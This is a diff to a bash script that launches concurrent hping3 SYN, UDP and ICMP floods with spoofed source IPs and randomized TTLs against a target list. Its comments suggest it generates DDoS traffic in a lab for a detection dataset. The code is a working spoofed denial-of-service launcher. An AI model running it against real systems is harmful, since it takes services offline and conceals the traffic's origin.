@@ -3,47 +3,69 @@
 # through SYN, UDP, and ICMP floods against the target set, round-robined
 # across both sources and protocols for maximum traffic-pattern diversity.
 #
+# One process per source, each running --flood (continuous, unbounded)
+# for the whole session: with the full pool this is 120 concurrent
+# unpaced floods, which overwhelmed the lab attacker VM's 2 vCPUs, found
+# 2026-12-09 when this was the first DDoS session to run and kernel
+# ksoftirqd became the top CPU consumer for the rest of the campaign.
+# --flood can't be time-sliced the way a bursty generator can (each
+# worker blocks inside hping3 for the whole duration), so the fix here is
+# a bounded random subset of sources rather than cycling through all of
+# them.
+#
 # Usage: ./multi_protocol_flood.sh [targets_file] [source_ips_file] [duration_seconds]
 
 set -e
 TARGETS_FILE="${1:-/tmp/targets.txt}"
 SOURCES_FILE="${2:-/tmp/source_ips.txt}"
 DURATION="${3:-150}"
+WORKER_COUNT=20
 
 mapfile -t TARGETS < "$TARGETS_FILE"
-mapfile -t SOURCES < "$SOURCES_FILE"
+mapfile -t ALL_SOURCES < "$SOURCES_FILE"
+mapfile -t SOURCES < <(printf '%s\n' "${ALL_SOURCES[@]}" | shuf -n "$WORKER_COUNT")
+[[ ${#SOURCES[@]} -eq 0 ]] && SOURCES=("${ALL_SOURCES[@]}")
 PROTOCOLS=("syn" "udp" "icmp")
 
 PIDS=()
 i=0
 
 launch_flood() {
-    local src="$1" dst_ip="$2" dst_port="$3" proto="$4"
+    local src="$1" dst_ip="$2" dst_port="$3" proto="$4" ttl="$5"
     case "$proto" in
         syn)
-            hping3 -S -p "$dst_port" -a "$src" --flood "$dst_ip" \
+            hping3 -S -p "$dst_port" -a "$src" --ttl "$ttl" --flood "$dst_ip" \
                 > "/tmp/flood_${src}_syn.log" 2>&1 &
             ;;
         udp)
-            hping3 --udp -p "$dst_port" -a "$src" --flood "$dst_ip" \
+            hping3 --udp -p "$dst_port" -a "$src" --ttl "$ttl" --flood "$dst_ip" \
                 > "/tmp/flood_${src}_udp.log" 2>&1 &
             ;;
         icmp)
             # ICMP has no port concept -- ignores dst_port
-            hping3 --icmp -a "$src" --flood "$dst_ip" \
+            hping3 --icmp -a "$src" --ttl "$ttl" --flood "$dst_ip" \
                 > "/tmp/flood_${src}_icmp.log" 2>&1 &
             ;;
     esac
     PIDS+=($!)
 }
 
+# Each of the WORKER_COUNT sources gets its own fixed random TTL for the
+# whole session: this scenario can't cycle TTL mid-flow the way
+# low_and_slow does (one unbounded --flood process per source, not short
+# batches), but 20 distinct constant TTLs mixed together in one window
+# still gives real ttl_variance, where leaving every source at hping3's
+# own default gave none at all (found 2026-12-10: ttl_variance read zero
+# for the majority of windows across every DDoS scenario except
+# low_and_slow/port_fixed_flood, the only two that randomized it).
 for src in "${SOURCES[@]}"; do
     target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
     dst_ip="${target%%:*}"
     dst_port="${target##*:}"
     proto="${PROTOCOLS[$((i % ${#PROTOCOLS[@]}))]}"
+    ttl=$(( RANDOM % 64 + 40 ))
 
-    launch_flood "$src" "$dst_ip" "$dst_port" "$proto"
+    launch_flood "$src" "$dst_ip" "$dst_port" "$proto" "$ttl"
     i=$((i + 1))
 done
 
